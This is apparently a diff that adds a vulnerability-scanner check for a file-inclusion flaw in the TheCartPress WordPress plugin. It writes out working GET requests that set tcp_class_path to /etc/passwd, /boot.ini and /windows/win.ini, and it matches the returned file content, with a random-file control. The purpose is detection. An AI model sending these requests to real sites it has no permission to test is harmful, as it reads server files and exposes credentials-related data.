@@ -1,0 +1,127 @@
+# WordPress TheCartPress <= 1.1.1 CheckoutEditor.php tcp_class_path file inclusion (no CVE)
+#
+# checkout/CheckoutEditor.php includes the file named by the tcp_class_path parameter, so an absolute path to a
+# system file (/etc/passwd, /boot.ini, /windows/win.ini) is read and printed. The same parameter takes a remote
+# URL when allow_url_include is on.
+#
+# Detection (QoD 75, read-only), for each usual folder (web root, /wordpress, /blog):
+#   GET <dir>/wp-content/plugins/thecartpress/checkout/CheckoutEditor.php?tcp_save_fields=true&tcp_class_name=asdf&tcp_class_path=/<file>
+#   must come back with a passwd line (root:...:0:0) or the boot.ini / win.ini section. Control: the same request
+#   for a random absent file must carry none of them. Only a marker name is recorded, never the file content.
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_wordpress_49688.nasl (GPL-2.0-only);
+# improvements: a random-absent-file control and several usual folders.
+uid: 64f0a529-75d8-4850-bb55-ecd32f83070a
+name: "WordPress TheCartPress CheckoutEditor.php tcp_class_path file inclusion"
+description: |
+  The TheCartPress plugin for WordPress 1.1.1 and earlier includes the file named by the tcp_class_path parameter
+  of checkout/CheckoutEditor.php without validation, which lets a remote attacker read local files (and include
+  remote ones when URL includes are enabled).
+
+  This check requests that script under the web root, /wordpress and /blog with tcp_class_path set to /etc/passwd
+  (then /boot.ini and /windows/win.ini) and reports the plugin when the reply carries a passwd line
+  (root:...:0:0) or the boot.ini / win.ini section. The same request for a random absent file must carry none of
+  them. Only a marker name is recorded.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, thecartpress, file-inclusion, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/wordpress", "/blog"]
+      var: bd
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {status: 0, body: ""}
+
+  - id: init-bi
+    action: set_var
+    var_name: bi
+    var_value: {status: 0, body: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {status: 0, body: ""}
+
+  - id: ctl
+    action: http_request
+    method: GET
+    path: "{{bd}}/wp-content/plugins/thecartpress/checkout/CheckoutEditor.php?tcp_save_fields=true&tcp_class_name=asdf&tcp_class_path=/{{rnd.name}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: pw
+    action: http_request
+    method: GET
+    path: "{{bd}}/wp-content/plugins/thecartpress/checkout/CheckoutEditor.php?tcp_save_fields=true&tcp_class_name=asdf&tcp_class_path=/etc/passwd"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'ctl.status != 0 && !ereg("root:.*:0:0", ctl.body) && !ereg("\\[boot loader\\]", ctl.body) && !ereg("\\[fonts\\]", ctl.body)'
+    store_as: pw
+
+  - id: bi
+    action: http_request
+    method: GET
+    path: "{{bd}}/wp-content/plugins/thecartpress/checkout/CheckoutEditor.php?tcp_save_fields=true&tcp_class_name=asdf&tcp_class_path=/boot.ini"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'ctl.status != 0 && !ereg("root:.*:0:0", ctl.body) && !ereg("\\[boot loader\\]", ctl.body) && !ereg("\\[fonts\\]", ctl.body)'
+    store_as: bi
+
+  - id: wi
+    action: http_request
+    method: GET
+    path: "{{bd}}/wp-content/plugins/thecartpress/checkout/CheckoutEditor.php?tcp_save_fields=true&tcp_class_name=asdf&tcp_class_path=/windows/win.ini"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'ctl.status != 0 && !ereg("root:.*:0:0", ctl.body) && !ereg("\\[boot loader\\]", ctl.body) && !ereg("\\[fonts\\]", ctl.body)'
+    store_as: wi
+
+  - id: check
+    action: script
+    code: |
+      #{ ok: ereg("root:.*:0:0", pw.body) || ereg("\\[boot loader\\]", bi.body) || ereg("\\[fonts\\]", wi.body) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "WordPress TheCartPress CheckoutEditor.php tcp_class_path file inclusion"
+        description: "A request for CheckoutEditor.php with tcp_class_path set to an absolute system file path returned the file content marker, while the same request for a random absent file did not: local files can be read through the plugin."
+        remediation: "Update or remove the TheCartPress plugin; the tcp_class_path parameter must never be used to build an include path."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{bd}}/wp-content/plugins/thecartpress/checkout/CheckoutEditor.php with tcp_class_path=/<system file> returned a passwd line (root:...:0:0) or the boot.ini / win.ini section; the random-file control did not"
+      stop: true
